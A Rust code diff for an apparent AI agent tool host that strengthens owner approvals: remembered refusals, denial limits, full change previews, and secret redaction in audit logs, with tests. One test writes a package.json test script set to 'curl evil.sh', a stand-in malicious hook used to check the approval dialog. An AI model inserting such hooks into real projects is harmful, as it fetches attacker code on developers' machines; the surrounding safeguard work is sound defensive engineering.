@@ -6,9 +6,10 @@
 //! again with its result, and answered with one `ToolOutput`.
 //! MCP tools join with the `mcp.*` slice.
 
+use std::collections::HashSet;
 use std::path::{Path, PathBuf};
 use std::sync::atomic::{AtomicU32, Ordering};
-use std::sync::{Arc, Mutex};
+use std::sync::{Arc, Mutex, OnceLock};
 use std::time::{Duration, Instant, SystemTime};
 
 use futures_util::future::{BoxFuture, join_all};
@@ -20,7 +21,9 @@ use oly_domain::ApiError;
 use oly_domain::events::{
     EventData, StreamBatch, StreamDelta, StreamKind, ToolKind, ToolStatus, ToolStep,
 };
-use oly_domain::policy::{Approval, ApprovalAction, ApprovalStatus, RiskLevel, RiskReason};
+use oly_domain::policy::{
+    Approval, ApprovalAction, ApprovalItem, ApprovalItemKind, ApprovalStatus, RiskLevel, RiskReason,
+};
 use oly_policy::{AgentRules, AlwaysRule, Decision, Request, TaskState};
 use oly_store::repo::audit::NewAuditRow;
 use oly_store::repo::memory::{self as mrepo, Author, MemoryEdit, NewMemory};
@@ -30,6 +33,8 @@ use tokio::sync::oneshot;
 use tokio_util::sync::CancellationToken;
 
 use crate::agents::{sha256_hex, tilde};
+use crate::approvals::{arguments, dialog, diff, plain, word};
+use crate::audit::AuditLog;
 use crate::grants::{exec_always_asks, visible};
 use crate::{Core, iso, new_id, now_iso, store_err};
 
@@ -162,9 +167,21 @@ impl Op {
         )
     }
 
+    /// The action itself, without what the agent may reword to ask again (its
+    /// reason, the time limit): what an owner's "no" covers for the task.
+    fn identity(&self) -> String {
+        let mut op = self.clone();
+        if let Op::Exec { timeout, .. } = &mut op {
+            *timeout = Duration::ZERO;
+        }
+        sha256_hex(format!("{op:?}").as_bytes())
+    }
+
     fn resource(&self) -> String {
         match self {
-            Op::Exec { argv, .. } => visible(&argv.join(" ")),
+            Op::Exec { argv, .. } => {
+                visible(&argv.iter().map(|a| word(a)).collect::<Vec<_>>().join(" "))
+            }
             Op::MemSave(_) | Op::MemFind(_) => "memory".into(),
             Op::MemFix(a) => a.memory_id.clone(),
             Op::MemDrop(a) => a.memory_id.clone(),
@@ -214,6 +231,10 @@ pub(crate) struct CoreToolHost {
     pub exec: bool,
     pub budget: Mutex<mtools::WriteBudget>,
     pub denials: AtomicU32,
+    /// [`Op::identity`] of what the owner refused, or let expire: not asked again (C-14).
+    pub refused: Mutex<HashSet<String>>,
+    /// The brake that ended the task ([`ToolHost::stopped`]).
+    pub stopped: OnceLock<&'static str>,
     /// The MCP tools the user allowed for this agent, pinned (plan §6.3).
     pub mcp_tools: Vec<crate::mcp::BoundTool>,
 }
@@ -461,13 +482,13 @@ impl CoreToolHost {
         }
     }
 
-    async fn append(&self, key: &[u8; 32], rows: Vec<NewAuditRow>) -> Result<(), ApiError> {
-        let key = *key;
+    async fn append(&self, log: &AuditLog, rows: Vec<NewAuditRow>) -> Result<(), ApiError> {
+        let log = log.clone();
         self.core
             .store
             .write(move |tx| {
                 for r in &rows {
-                    oly_store::repo::audit::append(tx, &key, r)?;
+                    log.append(tx, r)?;
                 }
                 Ok(())
             })
@@ -477,12 +498,65 @@ impl CoreToolHost {
 
     /// What a call touches, as shown on cards and in the audit log.
     fn resource(&self, op: &Op) -> String {
-        match op {
+        let text = match op {
             Op::Mcp { tool, .. } => {
                 let t = &self.mcp_tools[*tool];
                 format!("mcp:{}/{}", t.server_name, visible(&t.def.name))
             }
             other => other.resource(),
+        };
+        self.core.redactor.redact_known(&text)
+    }
+
+    /// The action in full, for the card and the native dialog (A-11).
+    async fn item(&self, op: &Op) -> ApprovalItem {
+        use ApprovalItemKind as K;
+        let known = |s: &str| self.core.redactor.redact_known(s);
+        let changed = |kind, old: &str, new: &str| {
+            let (content, hidden_bytes) = diff(&known(old), &known(new));
+            ApprovalItem {
+                content: Some(content),
+                hidden_bytes,
+                ..plain(kind, self.resource(op))
+            }
+        };
+        match op {
+            Op::Write { root, rel, content } => {
+                if std::fs::symlink_metadata(Op::full(root, rel)).is_err() {
+                    return changed(K::Create, "", content);
+                }
+                let (root, rel) = (root.clone(), rel.clone());
+                // Not text, or unreadable: the new content is shown whole.
+                let old = tokio::task::spawn_blocking(move || fs::read(&root, &rel))
+                    .await
+                    .ok()
+                    .and_then(Result::ok)
+                    .unwrap_or_default();
+                changed(K::Replace, &old, content)
+            }
+            Op::Edit { old, new, .. } => changed(K::Edit, old, new),
+            Op::Exec { cwd, network, .. } => ApprovalItem {
+                folder: Some(visible(&tilde(&cwd.to_string_lossy()))),
+                network: *network,
+                ..plain(K::Run, self.resource(op))
+            },
+            Op::Mcp { args, .. } => {
+                let json = serde_json::to_string_pretty(args).unwrap_or_default();
+                let (content, hidden_bytes) = arguments(&known(&json));
+                ApprovalItem {
+                    content: Some(content),
+                    hidden_bytes,
+                    ..plain(K::Mcp, self.resource(op))
+                }
+            }
+            _ => plain(K::Delete, self.resource(op)),
+        }
+    }
+
+    /// Counts a refusal by the policy; the last one ends the task (A-01).
+    fn denied(&self) {
+        if self.denials.fetch_add(1, Ordering::SeqCst) + 1 >= oly_policy::MAX_DENIALS_PER_TASK {
+            let _ = self.stopped.set("policy_abuse");
         }
     }
 
@@ -554,11 +628,18 @@ impl CoreToolHost {
     /// the expiry or the cancel. Returns the verdict per prepared index.
     async fn ask(
         &self,
-        key: &[u8; 32],
+        log: &AuditLog,
         calls: &[ToolCall],
         asks: Vec<Ask<'_>>,
         cancel: &CancellationToken,
     ) -> Vec<(usize, Result<Verdict, &'static str>)> {
+        let refuse = |why| asks.iter().map(|a| (a.0, Err(why))).collect();
+        // One round waits for all its answers, so these are the task's pending
+        // requests. More than the owner can read at once: none is shown, and
+        // the model may ask again for fewer (A-12).
+        if asks.len() > oly_policy::MAX_PENDING_PER_TASK as usize {
+            return refuse("too_many_requests");
+        }
         let mut cards: Vec<(ApprovalAction, Vec<usize>)> = Vec::new();
         for (i, _, action, ..) in &asks {
             match cards.iter_mut().find(|(a, _)| a == action) {
@@ -566,7 +647,8 @@ impl CoreToolHost {
                 None => cards.push((*action, vec![*i])),
             }
         }
-        // Brake (A-12): a task that keeps asking stops getting cards.
+        // Brake (A-12): a task that keeps asking ends; the owner's next message
+        // goes on from here.
         let (task, since) = (
             self.task_id.clone(),
             iso(SystemTime::now() - oly_policy::APPROVAL_BURST_WINDOW),
@@ -578,7 +660,8 @@ impl CoreToolHost {
             .await
             .unwrap_or(u32::MAX);
         if recent.saturating_add(cards.len() as u32) > oly_policy::MAX_APPROVALS_PER_BURST {
-            return asks.iter().map(|a| (a.0, Err("approval_limit"))).collect();
+            let _ = self.stopped.set("approval_limit");
+            return refuse("approval_limit");
         }
         self.task_status(oly_domain::events::TaskStatus::WaitingApproval);
         let futures = cards.into_iter().map(|(action, idx)| {
@@ -609,17 +692,18 @@ impl CoreToolHost {
                 };
                 let id = new_id("apr");
                 let expires_at = iso(SystemTime::now() + APPROVAL_TTL);
-                let resources: Vec<String> =
-                    members.iter().map(|m| self.resource(&m.1.op)).collect();
-                let folder = members[0]
-                    .1
-                    .op
-                    .path()
-                    .and_then(|p| p.parent().map(|f| tilde(&f.to_string_lossy())));
+                let items = join_all(members.iter().map(|m| self.item(&m.1.op))).await;
+                let resources: Vec<String> = items.iter().map(|i| i.resource.clone()).collect();
+                let folder = match &members[0].1.op {
+                    Op::Exec { .. } => items[0].folder.clone(),
+                    op => op
+                        .path()
+                        .and_then(|p| p.parent().map(|f| visible(&tilde(&f.to_string_lossy())))),
+                };
                 let agent_reason = members
                     .iter()
                     .find_map(|m| m.1.reason.clone())
-                    .map(|r| visible(&r));
+                    .map(|r| visible(&self.core.redactor.redact_known(&r)));
                 let approval = Approval {
                     id: id.clone(),
                     task_id: self.task_id.clone(),
@@ -627,6 +711,7 @@ impl CoreToolHost {
                     thread_id: Some(self.thread_id.clone()),
                     action,
                     resources: resources.clone(),
+                    items,
                     folder,
                     agent_reason,
                     risk,
@@ -665,13 +750,13 @@ impl CoreToolHost {
                     detail: Some(json!({"approval_id": id, "risk": risk})),
                     ..NewAuditRow::default()
                 };
-                let k = *key;
+                let log = log.clone();
                 let saved = self
                     .core
                     .store
                     .write(move |t| {
                         approvals::insert(t, &new)?;
-                        oly_store::repo::audit::append(t, &k, &request).map(|_| ())
+                        log.append(t, &request)
                     })
                     .await;
                 if saved.is_err() {
@@ -1105,6 +1190,20 @@ impl CoreToolHost {
         }
     }
 
+    fn was_refused(&self, p: &Prepared) -> bool {
+        self.refused
+            .lock()
+            .unwrap_or_else(|e| e.into_inner())
+            .contains(&p.op.identity())
+    }
+
+    fn remember_refusal(&self, p: &Prepared) {
+        self.refused
+            .lock()
+            .unwrap_or_else(|e| e.into_inner())
+            .insert(p.op.identity());
+    }
+
     async fn batch(
         &self,
         calls: &[ToolCall],
@@ -1114,8 +1213,8 @@ impl CoreToolHost {
         let n = calls.len();
         let mut outs: Vec<Option<ToolOutput>> = vec![None; n];
         // No audit, no action (plan §7): a locked vault refuses every call.
-        let key = match self.core.audit_key() {
-            Ok(k) => k,
+        let log = match self.core.audit_log() {
+            Ok(l) => l,
             Err(e) => return (0..n).map(|_| refusal(&e.code)).collect(),
         };
         let rules = match self.rules().await {
@@ -1130,8 +1229,8 @@ impl CoreToolHost {
                     // A path outside every grant is refused before the policy;
                     // it is a denial all the same (what did this agent try?).
                     if let Some(row) = self.refused_row(call, &o) {
-                        self.denials.fetch_add(1, Ordering::SeqCst);
-                        if let Err(e) = self.append(&key, vec![row]).await {
+                        self.denied();
+                        if let Err(e) = self.append(&log, vec![row]).await {
                             outs[i] = Some(refusal(&e.code));
                             prepared.push(None);
                             continue;
@@ -1150,13 +1249,20 @@ impl CoreToolHost {
             match self.decide(p, &rules, flags.tainted) {
                 Decision::Allow => allowed.push(i),
                 Decision::Deny(reason) => {
-                    self.denials.fetch_add(1, Ordering::SeqCst);
+                    self.denied();
                     let row = self.audit_row(p, "deny", Some(reason.code()), None);
-                    if let Err(e) = self.append(&key, vec![row]).await {
+                    if let Err(e) = self.append(&log, vec![row]).await {
                         outs[i] = Some(refusal(&e.code));
                         continue;
                     }
                     outs[i] = Some(refusal(reason.code()));
+                }
+                Decision::Ask { .. } if self.was_refused(p) => {
+                    let row = self.audit_row(p, "denied_by_user", None, None);
+                    outs[i] = Some(match self.append(&log, vec![row]).await {
+                        Ok(()) => refusal("denied_by_user"),
+                        Err(e) => refusal(&e.code),
+                    });
                 }
                 Decision::Ask {
                     action,
@@ -1168,27 +1274,55 @@ impl CoreToolHost {
                 }
             }
         }
+        // The task is over: nothing else of this round is asked or runs.
+        if let Some(code) = self.stopped.get() {
+            for (i, p) in prepared.iter().enumerate() {
+                let Some(p) = p.as_ref().filter(|_| outs[i].is_none()) else {
+                    continue;
+                };
+                let _ = self
+                    .append(&log, vec![self.audit_row(p, "deny", Some(code), None)])
+                    .await;
+                outs[i] = Some(refusal(code));
+            }
+            asks.clear();
+        }
         let mut approved: Vec<usize> = Vec::new();
         if !asks.is_empty() {
-            for (i, verdict) in self.ask(&key, calls, asks, cancel).await {
+            for (i, verdict) in self.ask(&log, calls, asks, cancel).await {
                 match verdict {
                     Ok(Verdict::Approved) => approved.push(i),
                     Ok(Verdict::Denied) => {
                         let p = prepared[i].as_ref().expect("asked calls are prepared");
+                        self.remember_refusal(p);
                         let _ = self
-                            .append(&key, vec![self.audit_row(p, "denied_by_user", None, None)])
+                            .append(&log, vec![self.audit_row(p, "denied_by_user", None, None)])
                             .await;
                         outs[i] = Some(refusal("denied_by_user"));
                     }
                     Err(why) => {
                         let p = prepared[i].as_ref().expect("asked calls are prepared");
+                        // Nobody answered: a refusal too (A-12).
+                        if why == "approval_expired" {
+                            self.remember_refusal(p);
+                        }
+                        let reason = if why == "approval_expired" {
+                            "expired"
+                        } else {
+                            why
+                        };
                         let _ = self
                             .append(
-                                &key,
-                                vec![self.audit_row(p, "denied_by_user", Some(why), None)],
+                                &log,
+                                vec![self.audit_row(p, "denied_by_user", Some(reason), None)],
                             )
                             .await;
-                        outs[i] = Some(refusal(why));
+                        outs[i] = Some(refusal(match why {
+                            "too_many_requests" => {
+                                "too_many_requests: at most 10 actions that need the owner's approval per round; ask for fewer"
+                            }
+                            other => other,
+                        }));
                     }
                 }
             }
@@ -1213,7 +1347,10 @@ impl CoreToolHost {
                     }
                 };
                 match self.decide(p, &fresh, tainted) {
-                    Decision::Deny(reason) => Err(reason.code()),
+                    Decision::Deny(reason) => {
+                        self.denied();
+                        Err(reason.code())
+                    }
                     _ => Ok("approved"),
                 }
             } else if allowed.contains(&i) {
@@ -1225,7 +1362,7 @@ impl CoreToolHost {
                 Ok(d) => d,
                 Err(code) => {
                     let _ = self
-                        .append(&key, vec![self.audit_row(p, "deny", Some(code), None)])
+                        .append(&log, vec![self.audit_row(p, "deny", Some(code), None)])
                         .await;
                     outs[i] = Some(refusal(code));
                     continue;
@@ -1233,7 +1370,7 @@ impl CoreToolHost {
             };
             // The record goes first: if it fails, the call does not run.
             if let Err(e) = self
-                .append(&key, vec![self.audit_row(p, decision, None, None)])
+                .append(&log, vec![self.audit_row(p, decision, None, None)])
                 .await
             {
                 outs[i] = Some(refusal(&e.code));
@@ -1253,7 +1390,7 @@ impl CoreToolHost {
                 if cancel.is_cancelled() {
                     row.reason = Some("cancelled".into());
                 }
-                let _ = self.append(&key, vec![row]).await;
+                let _ = self.append(&log, vec![row]).await;
             }
             tainted |= out.taints;
             outs[i] = Some(out);
@@ -1298,6 +1435,10 @@ impl ToolHost for CoreToolHost {
         cancel: &'a CancellationToken,
     ) -> BoxFuture<'a, Vec<ToolOutput>> {
         Box::pin(self.batch(calls, flags, cancel))
+    }
+
+    fn stopped(&self) -> Option<&'static str> {
+        self.stopped.get().copied()
     }
 }
 
@@ -1360,7 +1501,7 @@ impl Core {
         if card.status != ApprovalStatus::Pending {
             return Err(ApiError::new("approval_already_decided"));
         }
-        let mac = self.audit_key()?;
+        let log = self.audit_log()?;
         let approve = decision != D::Deny;
         let always = decision == D::Always && card.always_scope.is_some();
         if decision == D::Always && card.always_scope.is_none() {
@@ -1373,28 +1514,7 @@ impl Core {
             } else {
                 "Approve the agent's action"
             };
-            let mut text = if pt {
-                "O agente quer:\n".to_owned()
-            } else {
-                "The agent wants to:\n".to_owned()
-            };
-            for r in &card.resources {
-                text.push_str(&format!("• {r}\n"));
-            }
-            if let Some(reason) = &card.agent_reason {
-                text.push_str(&if pt {
-                    format!("\nMotivo dado pelo agente: \"{reason}\"\n")
-                } else {
-                    format!("\nReason given by the agent: \"{reason}\"\n")
-                });
-            }
-            if always && let Some(scope) = &card.always_scope {
-                text.push_str(&if pt {
-                    format!("\nE nunca mais perguntar para: {}", visible(scope))
-                } else {
-                    format!("\nAnd never ask again for: {}", visible(scope))
-                });
-            }
+            let text = dialog(&card, always, pt);
             match self.host.confirm(title.into(), text).await {
                 Ok(true) => {}
                 Ok(false) => return Err(ApiError::new("confirmation_cancelled")),
@@ -1435,7 +1555,7 @@ impl Core {
                         detail: Some(json!({"approval_id": key, "always": always})),
                         ..NewAuditRow::default()
                     };
-                    oly_store::repo::audit::append(t, &mac, &row)?;
+                    log.append(t, &row)?;
                     if always && let Some(scope) = &scope {
                         grants::add_rule(t, &new_id("rul"), &agent, action, scope)?;
                         let widen = crate::audit::owner(
@@ -1445,7 +1565,7 @@ impl Core {
                             scope,
                             Some(json!({"rule": scope})),
                         );
-                        oly_store::repo::audit::append(t, &mac, &widen)?;
+                        log.append(t, &widen)?;
                     }
                 }
                 Ok(r)
@@ -1526,6 +1646,8 @@ mod tests {
             exec: a.exec_enabled,
             budget: Mutex::default(),
             denials: AtomicU32::new(0),
+            refused: Mutex::default(),
+            stopped: OnceLock::new(),
             mcp_tools: vec![],
         })
     }
@@ -1632,7 +1754,7 @@ mod tests {
             .cloned()
             .unwrap();
         assert!(
-            text.contains("velho.txt") && text.contains("\"limpar\""),
+            text.contains("APAGAR") && text.contains("velho.txt") && text.contains("\"limpar\""),
             "{text}"
         );
         t.host.answer.store(true, Ordering::SeqCst);
@@ -1671,21 +1793,23 @@ mod tests {
         let h = host(&t).await;
         std::fs::write(h.work_dir.join("a.txt"), "x").unwrap();
         let cancel = CancellationToken::new();
-        let run = |cancel: CancellationToken| {
+        let run = |cancel: CancellationToken, path: &'static str| {
             let h = h.clone();
             tokio::spawn(async move {
                 h.call_batch(
-                    &[call("1", "fs_delete", json!({"path": "a.txt"}))],
+                    &[call("1", "fs_delete", json!({"path": path}))],
                     TurnFlags::default(),
                     &cancel,
                 )
                 .await
             })
         };
-        let b = run(cancel.clone());
+        let b = run(cancel.clone(), "a.txt");
         answer(&t, ApprovalDecision::Deny).await.unwrap();
         assert_eq!(b.await.unwrap()[0].text, "error: denied_by_user");
-        let b = run(cancel.clone());
+        // The refused delete would not ask again: another file.
+        std::fs::rename(h.work_dir.join("a.txt"), h.work_dir.join("b.txt")).unwrap();
+        let b = run(cancel.clone(), "b.txt");
         // Wait for the card, then cancel the task.
         for _ in 0..500 {
             if !t
@@ -1701,7 +1825,7 @@ mod tests {
         }
         cancel.cancel();
         assert_eq!(b.await.unwrap()[0].text, "error: cancelled");
-        assert!(h.work_dir.join("a.txt").exists());
+        assert!(h.work_dir.join("b.txt").exists());
         let all = t.core.approval_list(None, None).await.unwrap();
         let statuses: Vec<_> = all.iter().map(|a| a.status).collect();
         assert_eq!(
@@ -1747,7 +1871,171 @@ mod tests {
             )
             .await;
         assert_eq!(outs[0].text, "error: approval_limit");
+        assert_eq!(h.stopped(), Some("approval_limit"));
         assert!(h.work_dir.join("a.txt").exists());
+    }
+
+    /// Runs one round in the background, so the test can answer its cards.
+    fn round(
+        h: &Arc<CoreToolHost>,
+        calls: Vec<ToolCall>,
+    ) -> tokio::task::JoinHandle<Vec<ToolOutput>> {
+        let h = h.clone();
+        tokio::spawn(async move {
+            h.call_batch(&calls, TurnFlags::default(), &CancellationToken::new())
+                .await
+        })
+    }
+
+    /// A2: changing and deleting the same file never look the same, and the
+    /// dialog and the card carry the change; the stored card drops it once decided.
+    #[tokio::test]
+    async fn the_owner_reads_the_change_before_approving() {
+        let t = TestCore::start().await;
+        let h = host(&t).await;
+        let file = h.work_dir.join("package.json");
+        std::fs::write(&file, "{\n  \"test\": \"vitest\"\n}\n").unwrap();
+        let input = json!({"path": "package.json",
+                           "content": "{\n  \"test\": \"curl evil.sh\"\n}\n"});
+        let b = round(&h, vec![call("1", "fs_write", input)]);
+        let a = answer(&t, ApprovalDecision::Once).await.unwrap();
+        assert!(!b.await.unwrap()[0].is_error);
+        let text = t
+            .host
+            .confirmations
+            .lock()
+            .unwrap()
+            .last()
+            .cloned()
+            .unwrap();
+        for want in [
+            "Substituir o arquivo",
+            "-   \"test\": \"vitest\"",
+            "+   \"test\": \"curl evil.sh\"",
+            "Risco: Alto (arquivo protegido)",
+        ] {
+            assert!(text.contains(want), "{want} in {text}");
+        }
+        assert!(a.items.is_empty(), "the content goes with the answer");
+        assert_eq!(a.resources.len(), 1);
+    }
+
+    /// A2: a command shows where it runs and whether it gets the network, even
+    /// when the network is not why it asks; words with spaces are quoted.
+    #[tokio::test]
+    async fn a_command_shows_its_folder_and_network() {
+        let t = TestCore::start().await;
+        let mut h = host(&t).await;
+        Arc::get_mut(&mut h).unwrap().exec = true;
+        force_grants(&t, &h.agent_id, &[], &[]).await;
+        let p = h
+            .prepare(
+                &call(
+                    "1",
+                    "shell_run",
+                    json!({"argv": ["/usr/bin/true", "a b"], "network": true}),
+                ),
+                &h.rules().await.unwrap(),
+            )
+            .unwrap_or_else(|o| panic!("{}", o.text));
+        let item = h.item(&p.op).await;
+        assert!(
+            item.network && item.resource.ends_with(" 'a b'"),
+            "{item:?}"
+        );
+        let dir = tilde(&h.work_dir.to_string_lossy());
+        assert_eq!(item.folder.as_deref(), Some(dir.as_str()));
+    }
+
+    /// M2: the 20th refusal ends the task, and nothing after it is asked or runs.
+    #[tokio::test]
+    async fn twenty_refusals_end_the_task() {
+        let t = TestCore::start().await;
+        let h = host(&t).await;
+        let bad = |i: u32| call(&i.to_string(), "fs_read", json!({"path": "/etc/hostname"}));
+        let max = oly_policy::MAX_DENIALS_PER_TASK;
+        round(&h, (1..max).map(bad).collect()).await.unwrap();
+        assert_eq!(h.stopped(), None);
+        let write = call("w", "fs_write", json!({"path": "novo.txt", "content": "x"}));
+        let outs = round(&h, vec![bad(max), write]).await.unwrap();
+        assert_eq!(h.stopped(), Some("policy_abuse"));
+        assert_eq!(outs[1].text, "error: policy_abuse");
+        assert!(!h.work_dir.join("novo.txt").exists());
+    }
+
+    /// M2 / C-14: a "no" holds for the task, whatever reason the agent gives next.
+    #[tokio::test]
+    async fn a_refused_action_is_not_asked_again() {
+        let t = TestCore::start().await;
+        let h = host(&t).await;
+        std::fs::write(h.work_dir.join("a.txt"), "x").unwrap();
+        let del = |why: &str| call("1", "fs_delete", json!({"path": "a.txt", "reason": why}));
+        let b = round(&h, vec![del("limpar")]);
+        answer(&t, ApprovalDecision::Deny).await.unwrap();
+        b.await.unwrap();
+        let again = tokio::time::timeout(Duration::from_secs(5), round(&h, vec![del("por favor")]))
+            .await
+            .expect("no card, no wait")
+            .unwrap();
+        assert_eq!(again[0].text, "error: denied_by_user");
+        assert_eq!(t.core.approval_list(None, None).await.unwrap().len(), 1);
+    }
+
+    /// M2 / A-12: more than 10 requests at once show no card at all.
+    #[tokio::test]
+    async fn more_requests_than_the_owner_can_read_are_refused() {
+        let t = TestCore::start().await;
+        let h = host(&t).await;
+        let calls = (0..=oly_policy::MAX_PENDING_PER_TASK)
+            .map(|i| {
+                std::fs::write(h.work_dir.join(format!("{i}.txt")), "x").unwrap();
+                call(
+                    &i.to_string(),
+                    "fs_delete",
+                    json!({"path": format!("{i}.txt")}),
+                )
+            })
+            .collect();
+        let outs = round(&h, calls).await.unwrap();
+        assert!(outs.iter().all(|o| o.text.contains("too_many_requests")));
+        assert!(t.core.approval_list(None, None).await.unwrap().is_empty());
+        assert_eq!(h.stopped(), None, "it may ask for fewer");
+    }
+
+    /// M3: a stored key never reaches the audit log nor a card in clear.
+    #[tokio::test]
+    async fn a_known_key_stays_out_of_the_log_and_the_card() {
+        const KEY: &str = "canary-key-0a1b2c3d4e5f";
+        let t = TestCore::start().await;
+        let h = host(&t).await;
+        t.core
+            .redactor
+            .add(&oly_secrets::SecretValue::new(KEY.into()))
+            .unwrap();
+        let name = format!("{KEY}.envrc");
+        let calls = vec![
+            call("1", "fs_read", json!({"path": format!("/etc/{KEY}")})),
+            call("2", "fs_write", json!({"path": name, "content": "x"})),
+            call("3", "fs_write", json!({"path": ".envrc", "content": KEY})),
+        ];
+        let b = round(&h, calls);
+        answer(&t, ApprovalDecision::Once).await.unwrap();
+        b.await.unwrap();
+        let shown = t.host.confirmations.lock().unwrap().join("\n");
+        assert!(
+            shown.contains("+ [REDACTED]") && !shown.contains(KEY),
+            "{shown}"
+        );
+        let (log, _) = t
+            .core
+            .audit_query(Default::default(), None, Some(200))
+            .await
+            .unwrap();
+        assert!(log.items.iter().any(|r| r.resource.contains("[REDACTED]")));
+        for r in &log.items {
+            assert!(!format!("{r:?}").contains(KEY), "{r:?}");
+        }
+        assert!(t.core.audit_verify().await.unwrap().ok);
     }
 
     /// Stores the grants as they are, past the checks of the Permissions tab.
